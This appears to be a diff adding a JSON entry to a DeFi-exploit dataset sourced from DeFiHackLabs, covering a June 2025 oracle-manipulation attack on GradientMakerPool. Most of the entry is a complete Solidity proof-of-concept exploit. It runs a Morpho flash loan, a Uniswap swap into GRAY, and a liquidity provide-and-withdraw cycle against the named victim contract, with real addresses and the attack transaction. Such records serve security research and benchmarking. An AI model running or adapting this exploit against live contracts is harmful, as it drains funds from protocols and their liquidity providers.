@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250623_gradientmakerpool",
+  "slug": "gradientmakerpo_oraclemanipulat",
+  "vuln_type": "Oracle-Manipulation",
+  "protocol_name": "GradientMakerPool",
+  "attack_date": "2025-06-23",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "GradientMakerPool - Price Oracle Manipulation - Lost: 5k USD - Lost: 5k USD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 5k USD\n// Attacker : https://etherscan.io/address/0x1234567a98230550894bf93e2346a8bc5c3b36e3\n// Attack Contract : https://etherscan.io/address/0xcb4059bb021f4cf9d90267b7961125210cedb792\n// Vulnerable Contract : https://etherscan.io/address/0x37Ea5f691bCe8459C66fFceeb9cf34ffa32fdadC\n// Attack Tx : https://etherscan.io/tx/0xb5cfa3f86ce9506e2364475dc43c44de444b079d4752edbffcdad7d1654b1f67\n\n// @Info\n// Vulnerable Contract Code : https://etherscan.io/address/0x37Ea5f691bCe8459C66fFceeb9cf34ffa32fdadC#code\n\n// @Analysis\n// Post-mortem : https://t.me/defimon_alerts/1340\n// Twitter Guy : N/A\n// Hacking God : N/A\npragma solidity ^0.8.0;\n\ncontract GradientPool is BaseTestWithBalanceLog {\n   \n   // State variables\n    uint256 private constant blocknumToForkFrom = 22765113; // blocknumToForkFrom - 1\n    uint256 private constant BORROW_AMOUNT = 3 ether; // 3e18 wei (3000000000000000000)\n    uint256 private constant WETH_WITHDRAW_AMOUNT = 1 ether;\n    uint256 private constant SWAP_AMOUNT_OUT = 1000 ether; // 1000e18\n    uint256 private constant SWAP_AMOUNT_IN_MAX = 1000 ether; // 1000e18\n    uint256 private constant LIQUIDITY_AMOUNT = 950 ether; // 950e18\n    uint256 private constant WITHDRAW_SHARES = 10000;\n    uint256 private constant WETH_DEPOSIT_AMOUNT = 4.010899131704627093 ether; // Precise wei value\n    uint256 private constant DEADLINE = 1750657343;\n\n    IGradientMarketMakerPool gradientPool = IGradientMarketMakerPool(0x37Ea5f691bCe8459C66fFceeb9cf34ffa32fdadC);\n    IMorphoBuleFlashLoan morphoBlue = IMorphoBuleFlashLoan(0xBBBBBbbBBb9cC5e90e3b3Af64bdAF62C37EEFFCb);\n    IWETH weth = IWETH(payable(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2));\n    IUniswapV2Router router = IUniswapV2Router(payable(0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D));\n    IERC20 gray = IERC20(0xa776A95223C500E81Cb0937B291140fF550ac3E4);\n\n\n\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(weth);\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        morphoBlue.flashLoan(address(weth), BORROW_AMOUNT, \"\");\n    }\n\n    function onMorphoFlashLoan(uint256 amount, bytes calldata /* data */) external {\n        // Approve Morpho for repayment\n        weth.approve(address(morphoBlue), BORROW_AMOUNT);\n\n        // Withdraw WETH to ETH\n        weth.withdraw(WETH_WITHDRAW_AMOUNT);\n\n        // Approve Uniswap router for WETH\n        weth.approve(address(router), WETH_WITHDRAW_AMOUNT);\n\n        // Swap WETH for GRAY on Uniswap\n        address[] memory path = new address[](2);\n        path[0] = address(weth);\n        path[1] = address(gray);\n        router.swapTokensForExactTokens(\n            SWAP_AMOUNT_OUT,\n            SWAP_AMOUNT_IN_MAX,\n            path,\n            address(this),\n            DEADLINE\n        );\n        \n\n        // Approve GradientPool for GRAY\n        gray.approve(address(gradientPool), type(uint256).max);\n\n        // Provide liquidity to GradientPool with ETH\n        uint256 ethAmount =  632090074270700494;\n        gradientPool.provideLiquidity{value: ethAmount}(address(gray), LIQUIDITY_AMOUNT, 0);\n        \n\n        // Withdraw liquidity\n        gradientPool.withdrawLiquidity(address(gray), WITHDRAW_SHARES);\n      \n\n        // Deposit ETH back to WETH for repayment\n        weth.deposit{value: WETH_DEPOSIT_AMOUNT}();\n\n    }\n\n     // Fallback to receive ETH from WETH withdraw\n    receive() external payable {}\n}\n\n\ninterface IGradientMarketMakerPool {\n    function provideLiquidity(\n        address token,\n        uint256 tokenAmount,\n        uint256 minTokenAmount\n    ) external payable;\n\n    function withdrawLiquidity(\n        address token,\n        uint256 shares\n    ) external;\n}\n\n\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-06/GradientMakerPool_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "5k USD"
+  }
+}
